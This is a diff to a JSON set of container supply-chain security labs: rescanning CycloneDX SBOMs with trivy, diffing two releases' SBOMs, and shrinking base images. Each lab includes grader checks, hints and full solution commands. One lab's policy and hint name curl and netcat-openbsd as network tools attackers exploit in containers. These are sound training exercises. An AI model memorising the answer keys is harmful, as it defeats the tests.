  \"type\": \"operating-system\",\n      \"name\": \"debian\",\n      \"version\": \"12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/apt@2.6.1?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"apt\",\n      \"version\": \"2.6.1\",\n      \"purl\": \"pkg:deb/debian/apt@2.6.1?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/base-files@12.4%2Bdeb12u8?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"base-files\",\n      \"version\": \"12.4+deb12u8\",\n      \"purl\": \"pkg:deb/debian/base-files@12.4%2Bdeb12u8?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/bash@5.2.15-2%2Bb7?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"bash\",\n      \"version\": \"5.2.15-2+b7\",\n      \"purl\": \"pkg:deb/debian/bash@5.2.15-2%2Bb7?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/ca-certificates@20230311?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"ca-certificates\",\n      \"version\": \"20230311\",\n      \"purl\": \"pkg:deb/debian/ca-certificates@20230311?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/coreutils@9.1-1?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"coreutils\",\n      \"version\": \"9.1-1\",\n      \"purl\": \"pkg:deb/debian/coreutils@9.1-1?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libc6@2.36-9%2Bdeb12u9?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"libc6\",\n      \"version\": \"2.36-9+deb12u9\",\n      \"purl\": \"pkg:deb/debian/libc6@2.36-9%2Bdeb12u9?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libexpat1@2.5.0-1%2Bdeb12u1?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"libexpat1\",\n      \"version\": \"2.5.0-1+deb12u1\",\n      \"purl\": \"pkg:deb/debian/libexpat1@2.5.0-1%2Bdeb12u1?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libssl3@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"libssl3\",\n      \"version\": \"3.0.15-1~deb12u1\",\n      \"purl\": \"pkg:deb/debian/libssl3@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/openssl@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"openssl\",\n      \"version\": \"3.0.15-1~deb12u1\",\n      \"purl\": \"pkg:deb/debian/openssl@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:generic/python@3.12\",\n      \"type\": \"library\",\n      \"name\": \"python\",\n      \"version\": \"3.12\",\n      \"purl\": \"pkg:generic/python@3.12\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/tzdata@2024b-0%2Bdeb12u1?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"tzdata\",\n      \"version\": \"2024b-0+deb12u1\",\n      \"purl\": \"pkg:deb/debian/tzdata@2024b-0%2Bdeb12u1?arch=amd64&distro=debian-12.8\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/zlib1g@1%3A1.2.13.dfsg-1?arch=amd64&distro=debian-12.8\",\n      \"type\": \"library\",\n      \"name\": \"zlib1g\",\n      \"version\": \"1:1.2.13.dfsg-1\",\n      \"purl\": \"pkg:deb/debian/zlib1g@1%3A1.2.13.dfsg-1?arch=amd64&distro=debian-12.8\"\n    }\n  ]\n}\n"
+        },
+        {
+          "path": "/root/sboms/build-agent.cdx.json",
+          "content": "{\n  \"$schema\": \"http://cyclonedx.org/schema/bom-1.6.schema.json\",\n  \"bomFormat\": \"CycloneDX\",\n  \"specVersion\": \"1.6\",\n  \"serialNumber\": \"urn:uuid:4bcea008-d4e6-46e0-aa43-df2d8062b933\",\n  \"version\": 1,\n  \"metadata\": {\n    \"timestamp\": \"2026-01-15T09:00:00+00:00\",\n    \"tools\": {\n      \"components\": [\n        {\n          \"type\": \"application\",\n          \"group\": \"aquasecurity\",\n          \"name\": \"trivy\",\n          \"version\": \"0.56.2\"\n        }\n      ]\n    },\n    \"component\": {\n      \"bom-ref\": \"pkg:oci/node:16\",\n      \"type\": \"container\",\n      \"name\": \"node:16\",\n      \"properties\": [\n        {\n          \"name\": \"aquasecurity:trivy:RepoDigest\",\n          \"value\": \"docker.io/library/node@sha256:f77a1aef2da8d83e45ec990f45df50f1a286c5fe8bbfb8c6e4246c6389705c0b\"\n        },\n        {\n          \"name\": \"aquasecurity:trivy:SchemaVersion\",\n          \"value\": \"2\"\n        }\n      ]\n    }\n  },\n  \"components\": [\n    {\n      \"bom-ref\": \"99bbefc3-b7dd-47e5-a183-c66aa5ceb1f0\",\n      \"type\": \"operating-system\",\n      \"name\": \"debian\",\n      \"version\": \"11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/apt@2.2.4?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"apt\",\n      \"version\": \"2.2.4\",\n      \"purl\": \"pkg:deb/debian/apt@2.2.4?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/base-files@11.1%2Bdeb11u7?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"base-files\",\n      \"version\": \"11.1+deb11u7\",\n      \"purl\": \"pkg:deb/debian/base-files@11.1%2Bdeb11u7?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/bash@5.1-2%2Bdeb11u1?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"bash\",\n      \"version\": \"5.1-2+deb11u1\",\n      \"purl\": \"pkg:deb/debian/bash@5.1-2%2Bdeb11u1?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/coreutils@8.32-4%2Bb1?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"coreutils\",\n      \"version\": \"8.32-4+b1\",\n      \"purl\": \"pkg:deb/debian/coreutils@8.32-4%2Bb1?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/curl@7.74.0-1.3%2Bdeb11u7?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"curl\",\n      \"version\": \"7.74.0-1.3+deb11u7\",\n      \"purl\": \"pkg:deb/debian/curl@7.74.0-1.3%2Bdeb11u7?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/gzip@1.10-4%2Bdeb11u1?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"gzip\",\n      \"version\": \"1.10-4+deb11u1\",\n      \"purl\": \"pkg:deb/debian/gzip@1.10-4%2Bdeb11u1?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libc6@2.31-13%2Bdeb11u6?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"libc6\",\n      \"version\": \"2.31-13+deb11u6\",\n      \"purl\": \"pkg:deb/debian/libc6@2.31-13%2Bdeb11u6?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libssl1.1@1.1.1n-0%2Bdeb11u5?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"libssl1.1\",\n      \"version\": \"1.1.1n-0+deb11u5\",\n      \"purl\": \"pkg:deb/debian/libssl1.1@1.1.1n-0%2Bdeb11u5?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:generic/node@16\",\n      \"type\": \"library\",\n      \"name\": \"node\",\n      \"version\": \"16\",\n      \"purl\": \"pkg:generic/node@16\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/nodejs@16.20.2?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"nodejs\",\n      \"version\": \"16.20.2\",\n      \"purl\": \"pkg:deb/debian/nodejs@16.20.2?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/openssl@1.1.1n-0%2Bdeb11u5?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"openssl\",\n      \"version\": \"1.1.1n-0+deb11u5\",\n      \"purl\": \"pkg:deb/debian/openssl@1.1.1n-0%2Bdeb11u5?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/tar@1.34%2Bdfsg-1%2Bdeb11u1?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"tar\",\n      \"version\": \"1.34+dfsg-1+deb11u1\",\n      \"purl\": \"pkg:deb/debian/tar@1.34%2Bdfsg-1%2Bdeb11u1?arch=amd64&distro=debian-11.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/zlib1g@1%3A1.2.11.dfsg-2%2Bdeb11u2?arch=amd64&distro=debian-11.7\",\n      \"type\": \"library\",\n      \"name\": \"zlib1g\",\n      \"version\": \"1:1.2.11.dfsg-2+deb11u2\",\n      \"purl\": \"pkg:deb/debian/zlib1g@1%3A1.2.11.dfsg-2%2Bdeb11u2?arch=amd64&distro=debian-11.7\"\n    }\n  ]\n}\n"
+        },
+        {
+          "path": "/root/sboms/cache.cdx.json",
+          "content": "{\n  \"$schema\": \"http://cyclonedx.org/schema/bom-1.6.schema.json\",\n  \"bomFormat\": \"CycloneDX\",\n  \"specVersion\": \"1.6\",\n  \"serialNumber\": \"urn:uuid:4e2741ca-bbfa-40ed-a5aa-9a84bbff050a\",\n  \"version\": 1,\n  \"metadata\": {\n    \"timestamp\": \"2026-01-15T09:00:00+00:00\",\n    \"tools\": {\n      \"components\": [\n        {\n          \"type\": \"application\",\n          \"group\": \"aquasecurity\",\n          \"name\": \"trivy\",\n          \"version\": \"0.56.2\"\n        }\n      ]\n    },\n    \"component\": {\n      \"bom-ref\": \"pkg:oci/redis:7.4-alpine\",\n      \"type\": \"container\",\n      \"name\": \"redis:7.4-alpine\",\n      \"properties\": [\n        {\n          \"name\": \"aquasecurity:trivy:RepoDigest\",\n          \"value\": \"docker.io/library/redis@sha256:de13e74e14b98eb96bdf886791ae47686c3c5d29f9d5f85ea55206843e3fce26\"\n        },\n        {\n          \"name\": \"aquasecurity:trivy:SchemaVersion\",\n          \"value\": \"2\"\n        }\n      ]\n    }\n  },\n  \"components\": [\n    {\n      \"bom-ref\": \"6178f36f-f318-4052-a1e3-8500586ef348\",\n      \"type\": \"operating-system\",\n      \"name\": \"alpine\",\n      \"version\": \"3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"alpine-baselayout\",\n      \"version\": \"3.6.5-r0\",\n      \"purl\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"apk-tools\",\n      \"version\": \"2.14.4-r0\",\n      \"purl\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"busybox\",\n      \"version\": \"1.36.1-r29\",\n      \"purl\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"ca-certificates-bundle\",\n      \"version\": \"20240705-r0\",\n      \"purl\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libcrypto3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libssl3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"musl\",\n      \"version\": \"1.2.5-r0\",\n      \"purl\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:generic/redis@7.4\",\n      \"type\": \"library\",\n      \"name\": \"redis\",\n      \"version\": \"7.4\",\n      \"purl\": \"pkg:generic/redis@7.4\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"zlib\",\n      \"version\": \"1.3.1-r1\",\n      \"purl\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\"\n    }\n  ]\n}\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The affected SBOMs are listed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/critical-sboms.txt",
+            "matches": "^build-agent\\.cdx\\.json\\ningress\\.cdx\\.json\\n?$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The build agent scan was saved as JSON",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/root/build-agent-scan.json",
+            "query": "Results[0].Vulnerabilities[*].VulnerabilityID",
+            "includes": "CVE-2023-38545"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`trivy sbom <file>` reads a CycloneDX or SPDX document and matches its packages against the vulnerability database.",
+        "cost": 5
+      },
+      {
+        "text": "`trivy sbom -q --severity CRITICAL --exit-code 1 <file>` fails exactly when a CRITICAL finding exists, which is handy in a loop.",
+        "cost": 10
+      },
+      {
+        "text": "`trivy sbom -q -f json -o /root/build-agent-scan.json /root/sboms/build-agent.cdx.json`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cd /root/sboms",
+      "for f in build-agent.cdx.json cache.cdx.json ingress.cdx.json reports.cdx.json static-site.cdx.json; do trivy sbom -q --severity CRITICAL --exit-code 1 $f >/dev/null 2>&1 || echo $f; done > /root/critical-sboms.txt",
+      "cat /root/critical-sboms.txt",
+      "trivy sbom -q -f json -o /root/build-agent-scan.json /root/sboms/build-agent.cdx.json"
+    ],
+    "explanation": "An SBOM is an inventory of what is inside an artifact. Storing one per release means you can answer \"are we affected?\" for new CVEs without pulling or rebuilding images, and long after the image has been garbage collected from a registry.\n\nRescanning SBOMs regularly is how vulnerability management keeps up with disclosures: the SBOM does not change, but the vulnerability database does. Tools such as trivy, grype or Dependency-Track consume CycloneDX and SPDX alike.",
+    "references": [
+      "https://trivy.dev/latest/docs/target/sbom/",
+      "https://cyclonedx.org/use-cases/#vulnerability-management"
+    ]
+  },
+  {
+    "id": "lab-165",
+    "number": 165,
+    "title": "Spot Package Drift Between Releases",
+    "domain": 5,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "supply-chain",
+      "sbom",
+      "jq",
+      "release-review"
+    ],
+    "summary": "Compare the SBOMs of two releases to find packages that should not have appeared.",
+    "scenario": "`frontend` 1.5.0 is ready for release. Its SBOM is `/root/release/frontend-1.5.0.cdx.json`; the previous release's is `/root/release/frontend-1.4.0.cdx.json`.\n\n1. Write the names of the components that are in 1.5.0 but **not** in 1.4.0 to `/root/release/added.txt`, one per line, sorted.\n2. Release policy forbids network tools in production images. If any added component is one, write `REJECT` to `/root/release/decision.txt`, otherwise `APPROVE`.",
+    "setup": {
+      "files": [
+        {
+          "path": "/root/release/frontend-1.4.0.cdx.json",
+          "content": "{\n  \"$schema\": \"http://cyclonedx.org/schema/bom-1.6.schema.json\",\n  \"bomFormat\": \"CycloneDX\",\n  \"specVersion\": \"1.6\",\n  \"serialNumber\": \"urn:uuid:4a7b0ead-6101-475c-a1f9-75a98414e6aa\",\n  \"version\": 1,\n  \"metadata\": {\n    \"timestamp\": \"2026-01-15T09:00:00+00:00\",\n    \"tools\": {\n      \"components\": [\n        {\n          \"type\": \"application\",\n          \"group\": \"aquasecurity\",\n          \"name\": \"trivy\",\n          \"version\": \"0.56.2\"\n        }\n      ]\n    },\n    \"component\": {\n      \"bom-ref\": \"pkg:oci/registry.corp.example.com/shop/frontend:1.4.0\",\n      \"type\": \"container\",\n      \"name\": \"registry.corp.example.com/shop/frontend:1.4.0\",\n      \"properties\": [\n        {\n          \"name\": \"aquasecurity:trivy:RepoDigest\",\n          \"value\": \"registry.corp.example.com/shop/frontend@sha256:5e8c1a3f7b9d2e4c6a8f0b2d4e6c8a0f2b4d6e8a1c3e5f7b9d0a2c4e6f8b1d35\"\n        },\n        {\n          \"name\": \"aquasecurity:trivy:SchemaVersion\",\n          \"value\": \"2\"\n        }\n      ]\n    }\n  },\n  \"components\": [\n    {\n      \"bom-ref\": \"c93afd18-baec-418b-a52d-618d4149a41a\",\n      \"type\": \"operating-system\",\n      \"name\": \"alpine\",\n      \"version\": \"3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"alpine-baselayout\",\n      \"version\": \"3.6.5-r0\",\n      \"purl\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"apk-tools\",\n      \"version\": \"2.14.4-r0\",\n      \"purl\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"busybox\",\n      \"version\": \"1.36.1-r29\",\n      \"purl\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"ca-certificates-bundle\",\n      \"version\": \"20240705-r0\",\n      \"purl\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:generic/frontend@1.4.0\",\n      \"type\": \"library\",\n      \"name\": \"frontend\",\n      \"version\": \"1.4.0\",\n      \"purl\": \"pkg:generic/frontend@1.4.0\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libcrypto3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libssl3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"musl\",\n      \"version\": \"1.2.5-r0\",\n      \"purl\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"zlib\",\n      \"version\": \"1.3.1-r1\",\n      \"purl\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\"\n    }\n  ]\n}\n"
+        },
+        {
+          "path": "/root/release/frontend-1.5.0.cdx.json",
+          "content": "{\n  \"$schema\": \"http://cyclonedx.org/schema/bom-1.6.schema.json\",\n  \"bomFormat\": \"CycloneDX\",\n  \"specVersion\": \"1.6\",\n  \"serialNumber\": \"urn:uuid:5f1e2d3c-4b5a-4968-a7b6-c5d4e3f2a150\",\n  \"version\": 1,\n  \"metadata\": {\n    \"timestamp\": \"2026-01-15T09:00:00+00:00\",\n    \"tools\": {\n      \"components\": [\n        {\n          \"type\": \"application\",\n          \"group\": \"aquasecurity\",\n          \"name\": \"trivy\",\n          \"version\": \"0.56.2\"\n        }\n      ]\n    },\n    \"component\": {\n      \"bom-ref\": \"pkg:oci/registry.corp.example.com/shop/frontend:1.4.0\",\n      \"type\": \"container\",\n      \"name\": \"registry.corp.example.com/shop/frontend:1.5.0\",\n      \"properties\": [\n        {\n          \"name\": \"aquasecurity:trivy:RepoDigest\",\n          \"value\": \"registry.corp.example.com/shop/frontend@sha256:5e8c1a3f7b9d2e4c6a8f0b2d4e6c8a0f2b4d6e8a1c3e5f7b9d0a2c4e6f8b1d35\"\n        },\n        {\n          \"name\": \"aquasecurity:trivy:SchemaVersion\",\n          \"value\": \"2\"\n        }\n      ]\n    }\n  },\n  \"components\": [\n    {\n      \"bom-ref\": \"c93afd18-baec-418b-a52d-618d4149a41a\",\n      \"type\": \"operating-system\",\n      \"name\": \"alpine\",\n      \"version\": \"3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"alpine-baselayout\",\n      \"version\": \"3.6.5-r0\",\n      \"purl\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"apk-tools\",\n      \"version\": \"2.14.4-r0\",\n      \"purl\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"busybox\",\n      \"version\": \"1.36.1-r29\",\n      \"purl\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"ca-certificates-bundle\",\n      \"version\": \"20240705-r0\",\n      \"purl\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/curl@8.9.1-r2?arch=x86_64&distro=3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"curl\",\n      \"version\": \"8.9.1-r2\",\n      \"purl\": \"pkg:apk/alpine/curl@8.9.1-r2?arch=x86_64&distro=3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:generic/frontend@1.4.0\",\n      \"type\": \"library\",\n      \"name\": \"frontend\",\n      \"version\": \"1.4.0\",\n      \"purl\": \"pkg:generic/frontend@1.4.0\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libcrypto3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libcurl@8.9.1-r2?arch=x86_64&distro=3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libcurl\",\n      \"version\": \"8.9.1-r2\",\n      \"purl\": \"pkg:apk/alpine/libcurl@8.9.1-r2?arch=x86_64&distro=3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libssl3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"musl\",\n      \"version\": \"1.2.5-r0\",\n      \"purl\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/netcat-openbsd@1.226-r0?arch=x86_64&distro=3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"netcat-openbsd\",\n      \"version\": \"1.226-r0\",\n      \"purl\": \"pkg:apk/alpine/netcat-openbsd@1.226-r0?arch=x86_64&distro=3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"zlib\",\n      \"version\": \"1.3.1-r1\",\n      \"purl\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\"\n    }\n  ]\n}\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The added components are listed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/release/added.txt",
+            "matches": "^curl\\nlibcurl\\nnetcat-openbsd\\n?$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The release is rejected",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/release/decision.txt",
+            "matches": "^REJECT\\n?$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`jq -r '.components[].name' <sbom> | sort` lists the component names.",
+        "cost": 5
+      },
+      {
+        "text": "`grep -vxFf old.txt new.txt` prints the lines of `new.txt` that are not lines of `old.txt`.",
+        "cost": 10
+      },
+      {
+        "text": "`curl` and `netcat-openbsd` are network tools an attacker would love to find in a container.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cd /root/release",
+      "jq -r '.components[].name' frontend-1.4.0.cdx.json | sort > /tmp/old.txt",
+      "jq -r '.components[].name' frontend-1.5.0.cdx.json | sort > /tmp/new.txt",
+      "grep -vxFf /tmp/old.txt /tmp/new.txt > added.txt",
+      "cat added.txt",
+      "echo REJECT > decision.txt"
+    ],
+    "explanation": "Comparing SBOMs between releases turns \"what changed?\" into a reviewable list. Unexpected additions, such as a debugging tool, a second TLS library or a package from a new ecosystem, often mean someone changed the base image or the build, and they widen the attack surface or carry new vulnerabilities.\n\nMake the diff part of the release review, and pair it with an allow-list or deny-list of packages so the decision is automatic for the common cases.",
+    "references": [
+      "https://cyclonedx.org/specification/overview/",
+      "https://jqlang.github.io/jq/manual/"
+    ]
+  },
+  {
+    "id": "lab-166",
+    "number": 166,
+    "title": "Shrink Base Images to Cut Vulnerabilities",
+    "domain": 5,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "supply-chain",
+      "base-images",
+      "trivy",
+      "minimal-images"
+    ],
+    "summary": "Move workloads to smaller base images until the namespace has no HIGH or CRITICAL findings.",
+    "scenario": "Namespace `platform` runs three workloads on large, outdated images: `cache` (`redis:6.0`), `jobs` (`python:3.9`) and `api` (`node:16`).\n\n1. Move each to a smaller image of the **same software** that has no HIGH or CRITICAL vulnerabilities. Candidates available in the registry: `redis:7.4-alpine`, `python:3.12-slim`, `node:22-alpine`.\n2. All three Deployments must be ready, and `trivy k8s` for the namespace must report no HIGH or CRITICAL vulnerabilities.\n3. Record the old and new sizes from `crictl images` or trivy as you like; no file is required.",
+    "setup": {
+      "resources": [
